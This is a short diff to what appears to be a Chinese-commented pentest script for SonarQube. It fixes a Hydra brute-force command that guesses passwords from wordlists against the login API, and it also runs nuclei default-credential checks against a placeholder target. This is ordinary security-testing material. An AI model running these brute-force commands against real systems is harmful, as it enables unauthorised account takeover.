@@ -44,7 +44,7 @@ done
 # SonarQube 登录接口为 POST /api/authentication/login
 # Hydra HTTP-POST 爆破
 hydra -L users.txt -P passwords.txt TARGET -s 9000 \
-  http-post-form "/api/authentication/login:login=^USER^&password=<REDACTED> failed"
+  http-post-form "/api/authentication/login:login=^USER^&password=^PASS^:Authentication failed"
 
 # 使用 nuclei 检测默认凭据
 nuclei -t http/default-logins/sonarqube/ -u http://TARGET:9000
